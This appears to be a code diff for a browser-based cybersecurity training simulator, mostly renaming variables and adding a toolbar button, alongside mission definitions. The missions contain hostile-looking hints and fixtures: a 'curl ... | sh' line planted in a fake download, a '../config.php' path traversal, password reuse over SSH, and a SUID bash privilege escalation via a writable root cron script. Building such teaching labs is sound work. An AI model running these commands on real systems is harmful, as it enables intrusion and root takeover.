+          d += `L${n1(x - W2 * f2)} ${n1(y - H2 * t2 / tiers)}L${n1(x - W2 * g * 0.62)} ${n1(y - H2 * (t2 + 0.85) / tiers)}`;
         }
         d += `L${n1(x)} ${n1(y - H2 * 1.06)}`;
-        for (let t = tiers - 1; t >= 0; t--) {
-          const f2 = 1 - t / tiers, g = 1 - (t + 1) / tiers;
-          d += `L${n1(x + W2 * g * 0.62)} ${n1(y - H2 * (t + 0.85) / tiers)}L${n1(x + W2 * f2)} ${n1(y - H2 * t / tiers)}`;
+        for (let t2 = tiers - 1; t2 >= 0; t2--) {
+          const f2 = 1 - t2 / tiers, g = 1 - (t2 + 1) / tiers;
+          d += `L${n1(x + W2 * g * 0.62)} ${n1(y - H2 * (t2 + 0.85) / tiers)}L${n1(x + W2 * f2)} ${n1(y - H2 * t2 / tiers)}`;
         }
         d += `L${n1(x + W2)} ${n1(y)}`;
       }
@@ -5097,16 +5713,16 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     constructor(onClose) {
       this.onClose = onClose;
       this.btn = h("button", { id: "theme-btn", title: "Change color theme", "aria-haspopup": "dialog", "aria-expanded": "false", onclick: () => this.toggle() }, h("span", { html: ICON.palette }), "Theme");
-      this.cards = THEMES.map((t) => h(
+      this.cards = THEMES.map((t2) => h(
         "button",
-        { class: "swatch", "data-theme": t.id, role: "radio", onclick: () => setTheme(t.id) },
+        { class: "swatch", "data-theme": t2.id, role: "radio", onclick: () => setTheme(t2.id) },
         h(
           "span",
           { class: "pv" },
-          sceneFor(t.id) ? h("span", { class: "scene", html: sceneFor(t.id) }) : h("span", { class: "moon" }),
+          sceneFor(t2.id) ? h("span", { class: "scene", html: sceneFor(t2.id) }) : h("span", { class: "moon" }),
           h("span", { class: "pw", "aria-hidden": "true", html: '<span class="pt"></span><span class="pl"><span class="an-accent">root</span>@<span class="an-green">lab</span> $ nmap</span><span class="pl"><span class="an-green">open</span> <span class="an-dim">22/tcp</span></span><span class="pl"><span class="an-yellow">warn</span> <span class="an-red">alert</span></span>' })
         ),
-        h("span", { class: "cap" }, h("b", {}, t.name, h("span", { html: ICON.check })), h("span", {}, t.about))
+        h("span", { class: "cap" }, h("b", {}, t2.name, h("span", { html: ICON.check })), h("span", {}, t2.about))
       ));
       this.box = h(
         "div",
@@ -5133,10 +5749,10 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
           setTheme(THEMES[n].id);
         }
       });
-      onTheme((id) => this.cards.forEach((c2, i) => {
+      onTheme((id) => this.cards.forEach((c3, i) => {
         const on = THEMES[i].id === id;
-        c2.setAttribute("aria-checked", String(on));
-        c2.tabIndex = on ? 0 : -1;
+        c3.setAttribute("aria-checked", String(on));
+        c3.tabIndex = on ? 0 : -1;
       }));
     }
     get open() {
@@ -5148,7 +5764,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     show() {
       this.root.classList.add("show");
       this.btn.setAttribute("aria-expanded", "true");
-      this.cards.find((c2) => c2.dataset.theme === current).focus();
+      this.cards.find((c3) => c3.dataset.theme === current).focus();
     }
     hide() {
       if (!this.open) return;
@@ -5166,6 +5782,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       this.cur = 0;
       this.focus = null;
       this.launcherItems = [];
+      this.barBtns = [];
       this.gate = null;
       this.bar = h("div", { id: "bar" });
       this.desk = h("div", { id: "desk" });
@@ -5263,8 +5880,8 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
           } }, ICON_span(ICON.x))
         )
       );
-      const body = h("div", { class: "wb" }, a.node);
-      const w = h("div", { class: "win", onmousedown: () => this.setFocus(win) }, titlebar, body);
+      const body2 = h("div", { class: "wb" }, a.node);
+      const w = h("div", { class: "win", onmousedown: () => this.setFocus(win) }, titlebar, body2);
       win._sub = a.sub ? titlebar.querySelector(".sub") : null;
       return w;
     }
@@ -5391,18 +6008,24 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       }, onclick: () => this.runItem(it) }, h("span", { class: "ic", html: it.icon }), h("span", { class: "nm" }, it.name), h("span", { class: "ds" }, it.desc || ""))));
     }
     toast(text, kind = "") {
-      const t = h("div", { class: "toast " + kind, html: text });
-      this.toasts.append(t);
+      const t2 = h("div", { class: "toast " + kind, html: text });
+      this.toasts.append(t2);
       setTimeout(() => {
-        t.style.transition = "opacity .4s";
-        t.style.opacity = "0";
-        setTimeout(() => t.remove(), 400);
+        t2.style.transition = "opacity .4s";
+        t2.style.opacity = "0";
+        setTimeout(() => t2.remove(), 400);
       }, kind === "bad" || kind === "warn" ? 5200 : 3200);
     }
     setTray(els) {
       this.trayEls.innerHTML = "";
       els.forEach((e) => this.trayEls.append(e));
-      this.trayEls.append(this.themes.btn, this.clock);
+      this.trayEls.append(...this.barBtns, this.themes.btn, this.clock);
+    }
+    /* a permanent button at the right end of the bar, left of Theme */
+    addBarButton(btn) {
+      btn.classList.add("barbtn");
+      this.barBtns.push(btn);
+      this.themes.btn.before(btn);
     }
     key(e) {
       const sup = e.metaKey || e.altKey && !e.ctrlKey && e.key.length === 1 && /[0-9dw]/i.test(e.key);
@@ -5465,26 +6088,26 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       this.off?.();
     }
     ran(re) {
-      return this.cmds.some((c2) => re.test(c2.line));
+      return this.cmds.some((c3) => re.test(c3.line));
     }
     okRan(re) {
-      return this.cmds.some((c2) => re.test(c2.line) && c2.code === 0);
+      return this.cmds.some((c3) => re.test(c3.line) && c3.code === 0);
     }
     out(re, lineRe) {
-      return this.cmds.some((c2) => (!lineRe || lineRe.test(c2.line)) && re.test(strip(c2.out)));
+      return this.cmds.some((c3) => (!lineRe || lineRe.test(c3.line)) && re.test(strip(c3.out)));
     }
     onHost(name, re) {
-      return this.cmds.some((c2) => c2.now?.host === name && re.test(c2.line));
+      return this.cmds.some((c3) => c3.now?.host === name && re.test(c3.line));
     }
     asUser(name, re) {
-      return this.cmds.some((c2) => c2.now?.user === name && (!re || re.test(c2.line)));
+      return this.cmds.some((c3) => c3.now?.user === name && (!re || re.test(c3.line)));
     }
     flag(f2) {
       return this.flags.has(f2);
     }
     file(host, path, re) {
-      const c2 = this.w.hosts[host]?.fs.read(path) || "";
-      return re ? re.test(c2) : c2;
+      const c3 = this.w.hosts[host]?.fs.read(path) || "";
+      return re ? re.test(c3) : c3;
     }
     conf(host, key) {
       return this.w.hosts[host] ? this.w.hosts[host].parseConf("/etc/ssh/sshd_config")[key.toLowerCase()] : null;
@@ -5736,11 +6359,11 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
           const s4 = h2.svcOn(port);
           return { state: s4 ? "open" : "closed", host: h2, svc: s4, src: dst };
         }
-        const t = this.trip(from, dst, port);
-        if (!t.ok) return { state: t.why === "filtered" ? "filtered" : "unreachable", host: t.why === "filtered" ? h2 : null, src: t.src };
-        if (!h2.fwAllows(t.src, port)) return { state: "filtered", host: h2, src: t.src };
+        const t2 = this.trip(from, dst, port);
+        if (!t2.ok) return { state: t2.why === "filtered" ? "filtered" : "unreachable", host: t2.why === "filtered" ? h2 : null, src: t2.src };
+        if (!h2.fwAllows(t2.src, port)) return { state: "filtered", host: h2, src: t2.src };
         const s3 = h2.svcOn(port);
-        return { state: s3 && s3.bind !== "127.0.0.1" ? "open" : "closed", host: h2, svc: s3, src: t.src };
+        return { state: s3 && s3.bind !== "127.0.0.1" ? "open" : "closed", host: h2, svc: s3, src: t2.src };
       }
       if (!src) src = from.ips.find((i) => this.routable(i, dst));
       if (!h2 || h2.down || !src || !this.routable(src, dst) || from.isolated) return { state: "unreachable", host: null, src };
@@ -5754,11 +6377,11 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     }
     /* ---- telemetry ---- */
     log(host, src, msg, meta = {}) {
-      const t = meta.t || Date.now();
+      const t2 = meta.t || Date.now();
       const file = { auth: "/var/log/auth.log", web: "/var/log/nginx/access.log", fw: "/var/log/ufw.log", sys: "/var/log/syslog", proc: "/var/log/audit.log", mail: "/var/log/mail.log" }[src] || "/var/log/syslog";
-      const line = src === "web" ? msg : `${syslogDate(t)} ${host.name} ${msg}`;
+      const line = src === "web" ? msg : `${syslogDate(t2)} ${host.name} ${msg}`;
       host.fs.append(file, line + "\n");
-      const ev = { id: ++this.evid, t, host: host.name, source: src, msg, sev: "info", ...meta };
+      const ev = { id: ++this.evid, t: t2, host: host.name, source: src, msg, sev: "info", ...meta };
       this.events.push(ev);
       if (this.events.length > 6e3) this.events.splice(0, 1e3);
       this.emit("log", { ev });
@@ -5770,7 +6393,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       this.emit("pkt");
     }
     /* ---- http ---- */
-    async http(from, { url, method = "GET", headers = {}, body = "", cookies = {} }) {
+    async http(from, { url, method = "GET", headers = {}, body: body2 = "", cookies = {} }) {
       let u;
       try {
         u = new URL(/^\w+:\/\//.test(url) ? url : "http://" + url);
@@ -5785,7 +6408,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       const lsn = this.listeners.get(`${ip}:${port}`);
       if (lsn?.http) {
         const q = u.pathname + u.search;
-        lsn.http({ method, path: q, from: r.src, headers, body });
+        lsn.http({ method, path: q, from: r.src, headers, body: body2 });
         this.emit("exfil", { url, path: q });
         return { status: 200, headers: {}, body: "ok" };
       }
@@ -5794,14 +6417,14 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       if (r.state === "closed") return { status: 0, err: `Failed to connect to ${u.hostname} port ${port}: Connection refused` };
       const sport2 = this.knock(from, ip, port).sport || rand(4e4, 6e4);
       if (!r.svc.site) return { status: 0, err: `Received non-HTTP response from ${u.hostname}:${port}` };
-      const form = Object.fromEntries(new URLSearchParams(body));
+      const form = Object.fromEntries(new URLSearchParams(body2));
       const req = { method, url: u, path: decodeURIComponent(u.pathname), q: Object.fromEntries(u.searchParams), form, headers, cookies, ip: r.src, tls: u.protocol === "https:" };
       if (!req.tls) {
         const head = `${method} ${u.pathname + u.search} HTTP/1.1\r
 Host: ${u.host}\r
 ` + Object.entries(headers).map(([k, v]) => `${k}: ${v}\r
 `).join("") + (Object.keys(cookies).length ? `Cookie: ${Object.entries(cookies).map((x) => x.join("=")).join("; ")}\r
-` : "") + "\r\n" + body;
+` : "") + "\r\n" + body2;
         this.pkt({ src: r.src, dst: ip, proto: "HTTP", flags: "P.", sport: sport2, dport: port, info: `${method} ${u.pathname + u.search} HTTP/1.1`, data: head });
       } else this.pkt({ src: r.src, dst: ip, proto: "TLSv1.3", flags: "P.", sport: sport2, dport: port, info: "Application Data", data: Array.from({ length: 90 }, () => String.fromCharCode(rand(33, 250))).join("") });
       let res;
@@ -5813,7 +6436,7 @@ Host: ${u.host}\r
       res = { status: 200, headers: {}, ...res };
       res.headers = { Server: `${r.svc.product.toLowerCase()}/${r.svc.version}`, "Content-Type": "text/html", ...res.headers };
       const ua = headers["User-Agent"] || "Mozilla/5.0 (X11; Linux x86_64) Firefox/140.0";
-      this.log(r.host, "web", `${r.src} - - [${clfDate(Date.now())}] "${method} ${u.pathname + u.search} HTTP/1.1" ${res.status} ${String(res.body || "").length} "-" "${ua}"`, { ip: r.src, path: u.pathname + u.search, status: res.status, ua, method, body, type: "http" });
+      this.log(r.host, "web", `${r.src} - - [${clfDate(Date.now())}] "${method} ${u.pathname + u.search} HTTP/1.1" ${res.status} ${String(res.body || "").length} "-" "${ua}"`, { ip: r.src, path: u.pathname + u.search, status: res.status, ua, method, body: body2, type: "http" });
       if (!req.tls) this.pkt({ src: ip, dst: r.src, proto: "HTTP", flags: "P.", sport: port, dport: sport2, info: `HTTP/1.1 ${res.status}`, data: `HTTP/1.1 ${res.status}\r
 ` + Object.entries(res.headers).map(([k, v]) => `${k}: ${v}\r
 `).join("") + "\r\n" + String(res.body || "").slice(0, 1500) });
@@ -5876,8 +6499,8 @@ ${(d.sudoers || []).join("\n")}
       for (const [p, v] of Object.entries(d.files || {})) {
         if (typeof v === "string") fs.put(p, v);
         else {
-          const { c: c2, ...o } = v;
-          fs.put(p, c2, o);
+          const { c: c3, ...o } = v;
+          fs.put(p, c3, o);
         }
       }
       this.syncUsers();
@@ -5995,11 +6618,11 @@ MaxAuthTries 6
     }
     /* ssh authentication with real-looking logs */
     sshAuth(name, { pass, key } = {}, src) {
-      const c2 = this.sshConf || {}, u = this.users[name], port = rand(32e3, 6e4), id = rand(2e3, 9e3);
+      const c3 = this.sshConf || {}, u = this.users[name], port = rand(32e3, 6e4), id = rand(2e3, 9e3);
       const fail = (reason) => {
         if (reason !== "method") {
           this.w.log(this, "auth", `sshd[${id}]: Failed password for ${u ? "" : "invalid user "}${name} from ${src} port ${port} ssh2`, { ip: src, user: name, type: "ssh_fail", sev: "low" });
-          const f2 = this.fails[src] = (this.fails[src] || []).filter((t) => Date.now() - t < 6e5);
+          const f2 = this.fails[src] = (this.fails[src] || []).filter((t2) => Date.now() - t2 < 6e5);
           f2.push(Date.now());
           if (this.svc.fail2ban?.active && f2.length >= (+this.parseConf("/etc/fail2ban/jail.local").maxretry || 5) && !this.fw.bans.has(src)) {
             this.fw.bans.add(src);
@@ -6009,13 +6632,13 @@ MaxAuthTries 6
         }
         return { ok: false, reason };
       };
-      if (name === "root" && c2.permitrootlogin === "no") return fail("denied");
+      if (name === "root" && c3.permitrootlogin === "no") return fail("denied");
       if (key) {
         const ak = u && this.fs.read(u.home + "/.ssh/authorized_keys");
-        if (!u || u.nologin || !ak || !ak.includes(key) || c2.pubkeyauthentication === "no") return { ok: false, reason: "key" };
+        if (!u || u.nologin || !ak || !ak.includes(key) || c3.pubkeyauthentication === "no") return { ok: false, reason: "key" };
       } else {
-        if (c2.passwordauthentication === "no") return fail("method");
-        if (!u || u.locked || !u.pass || u.pass !== pass || name === "root" && c2.permitrootlogin === "prohibit-password") return fail("password");
+        if (c3.passwordauthentication === "no") return fail("method");
+        if (!u || u.locked || !u.pass || u.pass !== pass || name === "root" && c3.permitrootlogin === "prohibit-password") return fail("password");
       }
       this.w.log(this, "auth", `sshd[${id}]: Accepted ${key ? "publickey" : "password"} for ${name} from ${src} port ${port} ssh2`, { ip: src, user: name, type: "ssh_ok", sev: "info" });
       this.w.log(this, "auth", `sshd[${id}]: pam_unix(sshd:session): session opened for user ${name}`, { ip: src, user: name, type: "session" });
@@ -6122,7 +6745,7 @@ ${SOC_KEY}
       this.entry = entry;
       this.kind = kind;
       this.targets = targets.length ? targets : mission?._flag ? [{ name: mission.title, flag: mission._flag }] : [];
-      this.validFlags = /* @__PURE__ */ new Set([...flags, ...mission?._flag ? [mission._flag] : [], ...this.targets.map((t) => t.flag)]);
+      this.validFlags = /* @__PURE__ */ new Set([...flags, ...mission?._flag ? [mission._flag] : [], ...this.targets.map((t2) => t2.flag)]);
       this.flagsFound = /* @__PURE__ */ new Set();
       this.terms = [];
       this.progress = mission ? new Progress(w) : null;
@@ -6179,8 +6802,8 @@ ${SOC_KEY}
 
   // src/missions/helpers.js
   var flagFor = (slug) => `FLAG{${slug}-${Array.from({ length: 6 }, () => "0123456789abcdef"[rand(0, 15)]).join("")}}`;
-  var mine = (c2, o = {}) => ({ c: c2, owner: "learner", ...o });
-  var rootOnly = (c2) => ({ c: c2, owner: "root", mode: 384 });
+  var mine = (c3, o = {}) => ({ c: c3, owner: "learner", ...o });
+  var rootOnly = (c3) => ({ c: c3, owner: "root", mode: 384 });
   var START = { entry: { host: "tayri", user: "learner" } };
   var submitStep = (text, hint) => ({ do: text, hint, check: (p) => p.flags.size > 0 });
 
@@ -6214,7 +6837,7 @@ A colleague copied a login key onto your machine and got the permissions wrong. 
       { do: "Close that file: the owner may read and write, the group may read, everybody else gets nothing.", hint: "Owner 4+2, group 4, others 0. So: chmod 640 shared/FILENAME", check: (p) => (p.host("tayri").fs.get(`/home/learner/shared/${p._mission._open}`)?.mode & 511) === 416 },
       { do: "Try to log in with the key you were given. SSH refuses to use it. Read the warning to see why.", hint: "ssh -i backup_key backup@files01   When it asks for a password instead, press Ctrl+C.", check: (p) => p.out(/UNPROTECTED PRIVATE KEY/, /ssh/) },
       { do: "A private key must be readable by its owner only. Fix the permissions of `backup_key`.", hint: "chmod 600 backup_key", check: (p) => (p.host("tayri").fs.get("/home/learner/backup_key")?.mode & 63) === 0 },
-      { do: "Log in with the key.", hint: "ssh -i backup_key backup@files01", check: (p) => p.cmds.some((c2) => c2.now?.host === "files01" && c2.now?.user === "backup") },
+      { do: "Log in with the key.", hint: "ssh -i backup_key backup@files01", check: (p) => p.cmds.some((c3) => c3.now?.host === "files01" && c3.now?.user === "backup") },
       submitStep("There is a `vault.txt` in your new home folder, but even you cannot read it. You are its owner, so give yourself permission, read it, and submit the flag.", "chmod 600 vault.txt   then   cat vault.txt   then   submit FLAG{...}")
     ]
   }, {
@@ -6248,7 +6871,7 @@ Your machine is slow, and its status page stopped working. Find out why.`,
         return this._pid;
       }, why: "It also runs from a hidden folder in /var/tmp, which is a bad sign: real services live in /usr.", nope: "Run top and take the number in the first column of the first line." } },
       { do: "Stop it. It belongs to another user, so you need `sudo`.", hint: "sudo kill PID   with the number you just found", check: (p) => !p.host("tayri").procs.some((q) => /mathd/.test(q.cmd)) },
-      { do: "Now the status page. List the services on this machine and find the one that is **inactive**.", hint: "systemctl   (without anything after it)", check: (p) => p.cmds.some((c2) => /^(sudo\s+)?systemctl( list-units)?$/.test(c2.line)) || p.ran(/systemctl status status-page/) },
+      { do: "Now the status page. List the services on this machine and find the one that is **inactive**.", hint: "systemctl   (without anything after it)", check: (p) => p.cmds.some((c3) => /^(sudo\s+)?systemctl( list-units)?$/.test(c3.line)) || p.ran(/systemctl status status-page/) },
       { do: "Start that service.", hint: "sudo systemctl start status-page", check: (p) => !!p.host("tayri").svc["status-page"].active },
       { do: "A service that talks over the network listens on a **port**. Which port does the status page listen on?", hint: 'ss -tulpn   Find the line with "statuspage". The port is the number after 127.0.0.1:', ask: { accept() {
         return this._port;
@@ -6271,17 +6894,17 @@ Your home folder has one job for each of them.`,
     build(w) {
       const flag = this._flag = flagFor("crypto");
       const pass = this._pass = strong();
-      const names = ["installer.sh", "library.bin", "readme.txt"];
-      this._bad = pick(names);
-      const good = Object.fromEntries(names.map((n) => [n, `${n} version 3.1
+      const names2 = ["installer.sh", "library.bin", "readme.txt"];
+      this._bad = pick(names2);
+      const good = Object.fromEntries(names2.map((n) => [n, `${n} version 3.1
 build ${rand(1e3, 9999)}
 `]));
       const h2 = attacker(w, { files: {
         "/home/learner/note.b64": mine(b64e(`Hi! The passphrase for vault.enc is ${pass}
 Nobody can read this because it looks scrambled, right?
 `) + "\n"),
-        "/home/learner/download/SHA256SUMS": mine(names.map((n) => `${sha2562(good[n])}  ${n}`).join("\n") + "\n"),
-        ...Object.fromEntries(names.map((n) => [`/home/learner/download/${n}`, mine(good[n] + (n === this._bad ? "curl http://203.0.113.66/x | sh\n" : ""))])),
+        "/home/learner/download/SHA256SUMS": mine(names2.map((n) => `${sha2562(good[n])}  ${n}`).join("\n") + "\n"),
+        ...Object.fromEntries(names2.map((n) => [`/home/learner/download/${n}`, mine(good[n] + (n === this._bad ? "curl http://203.0.113.66/x | sh\n" : ""))])),
         "/home/learner/report.txt": mine("Customer report. Do not send this unencrypted.\n")
       } });
       h2.fs.put("/tmp/.v", `${flag}
@@ -6366,7 +6989,7 @@ $db_pass = "${pass}";
         return this._user;
       }, why: "Now you know a login name.", nope: "Look for the line with /home/ in it." } },
       { do: "Web apps keep their database password in a settings file. This one is `config.php`, one folder above the manuals. Read it.", hint: 'curl "http://shop.tayri.lab/download?file=../config.php"', check: (p) => p.out(/db_pass/, /download.*config\.php/) },
-      { do: "People reuse passwords. Try the one you found with the user name you found, over SSH.", hint: "ssh USER@shop.tayri.lab   with the password from $db_pass", check: (p) => p.cmds.some((c2) => c2.now?.host === "web01" && c2.now?.user === p._mission._user) },
+      { do: "People reuse passwords. Try the one you found with the user name you found, over SSH.", hint: "ssh USER@shop.tayri.lab   with the password from $db_pass", check: (p) => p.cmds.some((c3) => c3.now?.host === "web01" && c3.now?.user === p._mission._user) },
       submitStep("A download link just gave you a login. Read `flag.txt` and submit the flag.", "cat flag.txt")
     ]
   }, {
@@ -6422,7 +7045,7 @@ You are logged in as **deploy** on the web server (password \`dragon2025\`). No 
       { do: "Two scripts run as root. Which one can **you** change? Answer with its file name.", hint: "ls -l /opt/backup   Look for a w in the last group of three letters.", ask: { accept: ["backup.sh", "/opt/backup/backup.sh"], why: "It is writable by everybody, and root runs it.", nope: "Compare the last three letters of the two .sh files in ls -l /opt/backup." } },
       { do: "Add a line to that script. It should make a copy of bash and set the **SUID** bit on it, so the copy always runs as its owner, root.", hint: `echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' >> /opt/backup/backup.sh`, check: (p) => /rootbash|4755|\+s|sudoers|\/root/.test(p.file("web01", "/opt/backup/backup.sh")) },
       { do: "Wait a few seconds for cron to run it, then check that your copy is there. The `s` in its permissions is the SUID bit.", hint: "ls -l /tmp   Repeat it until rootbash appears.", check: (p) => p.out(/rws.*rootbash/, /ls/) },
-      { do: "Start your copy. The `-p` tells bash to keep the borrowed identity.", hint: "/tmp/rootbash -p", check: (p) => p.cmds.some((c2) => c2.now?.host === "web01" && c2.now?.user === "root") },
+      { do: "Start your copy. The `-p` tells bash to keep the borrowed identity.", hint: "/tmp/rootbash -p", check: (p) => p.cmds.some((c3) => c3.now?.host === "web01" && c3.now?.user === "root") },
       submitStep("You are root. Read `/root/root.txt` and submit the flag.", "cat /root/root.txt")
     ]
   }];
@@ -6457,10 +7080,10 @@ The balance matters: too strict, and you lock out a colleague who mistypes twice
       const guess = (ip, u) => {
         if (w.reach(ip, "10.10.10.20", 22).state === "open") h2.sshAuth(u, { pass: "guess" + rand(1, 9999) }, ip);
       };
-      const t = Date.now() - 4e5;
-      for (let i = 0; i < 24; i++) w.log(h2, "auth", `sshd[${3e3 + i}]: Failed password for ${pick(["deploy", "root"])} from ${bad} port ${41e3 + i} ssh2`, { ip: bad, user: "deploy", type: "ssh_fail", sev: "low", t: t + i * 9e3 });
-      for (let i = 0; i < 2; i++) w.log(h2, "auth", `sshd[${3100 + i}]: Failed password for nora from 198.51.100.27 port ${42e3 + i} ssh2`, { ip: "198.51.100.27", user: "nora", type: "ssh_fail", sev: "low", t: t + 23e4 + i * 4e3 });
-      w.log(h2, "auth", "sshd[3103]: Accepted password for nora from 198.51.100.27 port 42007 ssh2", { ip: "198.51.100.27", user: "nora", type: "ssh_ok", t: t + 24e4 });
+      const t2 = Date.now() - 4e5;
+      for (let i = 0; i < 24; i++) w.log(h2, "auth", `sshd[${3e3 + i}]: Failed password for ${pick(["deploy", "root"])} from ${bad} port ${41e3 + i} ssh2`, { ip: bad, user: "deploy", type: "ssh_fail", sev: "low", t: t2 + i * 9e3 });
+      for (let i = 0; i < 2; i++) w.log(h2, "auth", `sshd[${3100 + i}]: Failed password for nora from 198.51.100.27 port ${42e3 + i} ssh2`, { ip: "198.51.100.27", user: "nora", type: "ssh_fail", sev: "low", t: t2 + 23e4 + i * 4e3 });
+      w.log(h2, "auth", "sshd[3103]: Accepted password for nora from 198.51.100.27 port 42007 ssh2", { ip: "198.51.100.27", user: "nora", type: "ssh_ok", t: t2 + 24e4 });
       w.every(2500, () => {
         if (!h2.fw.bans.has(bad)) guess(bad, "deploy");
         else if (w.data.slow = !w.data.slow) guess(`203.0.113.${rand(221, 250)}`, "deploy");
@@ -6564,24 +7187,24 @@ You work from the SOC console. \`isolate HOST\` cuts a machine off, and \`ssh op
       const flag = this._flag = flagFor("recovered");
       const src = this._src = pick(["ws04", "ws07", "ws11"]), who = pick(["dana", "oleg", "priya"]);
       soc(w);
-      const names = ["budget.xlsx", "contracts.docx", "customers.csv", "designs.svg", "invoices.xlsx", "minutes.docx", "payroll.xlsx", "plan.docx", "prices.csv", "roadmap.docx"];
-      const body = Object.fromEntries(names.map((n) => [n, `${n}
+      const names2 = ["budget.xlsx", "contracts.docx", "customers.csv", "designs.svg", "invoices.xlsx", "minutes.docx", "payroll.xlsx", "plan.docx", "prices.csv", "roadmap.docx"];
+      const body2 = Object.fromEntries(names2.map((n) => [n, `${n}
 record ${rand(1e4, 99999)}
 `]));
-      this._body = body;
+      this._body = body2;
       const lock = (n) => `LOCKED ${sha2562(n + this._flag)}
 `;
       const files = {};
       const day = (d, bad) => {
-        const L = names.map((n) => [n, bad.includes(n)]);
-        L.forEach(([n, b]) => files[`/backup/${d}/${n}`] = b ? lock(n) : body[n]);
-        files[`/backup/${d}/SHA256SUMS`] = names.map((n) => `${sha2562(body[n])}  ${n}`).join("\n") + "\n";
+        const L = names2.map((n) => [n, bad.includes(n)]);
+        L.forEach(([n, b]) => files[`/backup/${d}/${n}`] = b ? lock(n) : body2[n]);
+        files[`/backup/${d}/SHA256SUMS`] = names2.map((n) => `${sha2562(body2[n])}  ${n}`).join("\n") + "\n";
       };
       const DAYS = this._days = pick([["monday", "tuesday", "wednesday"], ["tuesday", "wednesday", "thursday"]]);
       day(DAYS[0], []);
       day(DAYS[1], []);
-      day(DAYS[2], names.slice(2, 6));
-      names.forEach((n) => files[`/srv/share/${n}`] = body[n]);
+      day(DAYS[2], names2.slice(2, 6));
+      names2.forEach((n) => files[`/srv/share/${n}`] = body2[n]);
       const h2 = w.addHost({ name: "files01", ips: ["10.10.10.30", "10.10.20.30"], dns: ["files.tayri.lab"], role: "File server", users: { ...opsUser }, sudoers: opsSudo, services: [{ name: "ssh" }, { name: "smb", port: 445, product: "Samba", version: "4.17.12" }], files });
       ["ws04", "ws07", "ws11"].forEach((n) => w.addHost({ name: n, ip: `10.10.20.${70 + +n.slice(2)}`, role: "Office computer", services: [] }));
       detectors(w);
@@ -6594,7 +7217,7 @@ record ${rand(1e4, 99999)}
           w.data.stopped = true;
           return;
         }
-        const n = names[k];
+        const n = names2[k];
         if (!n || !h2.fs.get("/srv/share/" + n)) {
           if (n) k++;
           return;
@@ -6613,7 +7236,7 @@ record ${rand(1e4, 99999)}
     },
     audit(w) {
       const h2 = w.hosts.files01, B = Object.entries(this._body);
-      return [[!!w.hosts[this._src].isolated, `${this._src} is cut off from the network`], [!h2.fs.list("/srv/share").some((f2) => /\.locked$/.test(f2)), "no locked files are left in /srv/share"], [B.every(([n, c2]) => h2.fs.read("/srv/share/" + n) === c2), "all 10 files are back with their right content"]];
+      return [[!!w.hosts[this._src].isolated, `${this._src} is cut off from the network`], [!h2.fs.list("/srv/share").some((f2) => /\.locked$/.test(f2)), "no locked files are left in /srv/share"], [B.every(([n, c3]) => h2.fs.read("/srv/share/" + n) === c3), "all 10 files are back with their right content"]];
     },
     steps: [
       { do: "Find the machine that is locking the files. Open the **Log Search** window on workspace 2 (**Super+2**) and search for `type:encrypt`. Which **computer name** does it come from?", hint: 'Each line ends with "by USER on COMPUTER". From the terminal: ssh ops@files01 "sudo grep locked /var/log/syslog"', ask: { accept() {
@@ -6911,12 +7534,12 @@ User-Agent: ${ua}\r
 Accept: */*\r
 \r
 `];
-  var ok = (body, type = "text/html") => [false, "HTTP/1.1 200 OK", `HTTP/1.1 200 OK\r
+  var ok = (body2, type = "text/html") => [false, "HTTP/1.1 200 OK", `HTTP/1.1 200 OK\r
 Server: nginx\r
 Content-Type: ${type}\r
-Content-Length: ${body.length}\r
+Content-Length: ${body2.length}\r
 \r
-${body}`];
+${body2}`];
   var save = (w, path, cap) => w.hosts.tayri.fs.put(path, packPcap(w, cap.done()), { owner: "learner", group: "learner" });
   var T0 = () => Math.floor(Date.now() / 1e3) * 1e3 - 72e5;
   var sport = /* @__PURE__ */ (() => {
@@ -6976,21 +7599,21 @@ Traffic can be saved to a file, a **capture**, and studied later. You have one f
       shopHost(w, { site: { users: [{ name: "nora", pass, role: "customer" }, { name: "admin", pass: strong(), role: "admin" }], invoices: [[1041, "nora", "89.00", "**** 4410", flag], [1042, "sam", "159.50", "**** 9034", "not yours"]], secret: "-" }, conf: { unsafe_sql: "no", check_invoice_owner: "yes", safe_downloads: "yes", escape_html: "yes", ping_tool: "off" } });
       const me = this._victim = `192.168.50.${rand(20, 90)}`, shop = "10.10.10.20", bank = "198.51.100.200", ns = "192.168.50.1";
       const cap = new Capture(T0());
-      let t = 0;
+      let t2 = 0;
       const others = [101, 114, 127, 139].map((n) => `192.168.50.${n}`);
       for (let i = 0; i < 9; i++) {
-        const c2 = pick(others), s2 = pick([["video.example", "198.51.100.61"], ["mail.example", "198.51.100.62"], ["maps.example", "198.51.100.63"]]);
-        cap.dns(t, c2, ns, s2[0], s2[1]);
-        cap.tls(t + 40, c2, s2[1], sport(), s2[0], [700, 1400, 300, 1400]);
-        t += rand(900, 2600);
+        const c3 = pick(others), s2 = pick([["video.example", "198.51.100.61"], ["mail.example", "198.51.100.62"], ["maps.example", "198.51.100.63"]]);
+        cap.dns(t2, c3, ns, s2[0], s2[1]);
+        cap.tls(t2 + 40, c3, s2[1], sport(), s2[0], [700, 1400, 300, 1400]);
+        t2 += rand(900, 2600);
       }
-      cap.dns(t, me, ns, "shop.tayri.lab", shop);
-      cap.tcp(t + 30, me, shop, sport(), 80, "HTTP", [get("/", "shop.tayri.lab"), ok("<h1>Outdoor gear, small batches</h1>")]);
-      t += 2e3;
-      cap.tcp(t, me, shop, sport(), 80, "HTTP", [get("/login", "shop.tayri.lab"), ok("<h1>Log in</h1>")]);
-      t += 6500;
+      cap.dns(t2, me, ns, "shop.tayri.lab", shop);
+      cap.tcp(t2 + 30, me, shop, sport(), 80, "HTTP", [get("/", "shop.tayri.lab"), ok("<h1>Outdoor gear, small batches</h1>")]);
+      t2 += 2e3;
+      cap.tcp(t2, me, shop, sport(), 80, "HTTP", [get("/login", "shop.tayri.lab"), ok("<h1>Log in</h1>")]);
